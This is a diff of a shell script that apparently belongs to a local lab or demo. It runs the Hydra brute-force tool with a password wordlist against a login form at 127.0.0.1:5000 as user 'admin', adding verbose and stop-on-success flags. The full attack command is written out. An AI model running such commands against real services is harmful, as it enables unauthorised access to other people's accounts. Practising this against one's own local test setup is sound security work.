@@ -23,9 +23,9 @@ fi
 # "/login:username=^USER^&password=^PASS^:Invalid credentials!"
 #   1. Path
 #   2. POST data (replacing user/pass with placeholders)
-#   3. Failure string (if this string is found, the attempt failed)
-
-hydra -l admin -P wordlists/passwords.txt 127.0.0.1 -s 5000 http-post-form "/login:username=^USER^&password=^PASS^:Invalid credentials!"
+# -V: Verbose mode (shows attempts)
+# -f: Stop when password is found
+hydra -V -f -l admin -P wordlists/passwords.txt -s 5000 127.0.0.1 http-post-form "/login:username=^USER^&password=^PASS^:F=Invalid credentials"
 
 echo "============================================="
 echo "Attack Finished."
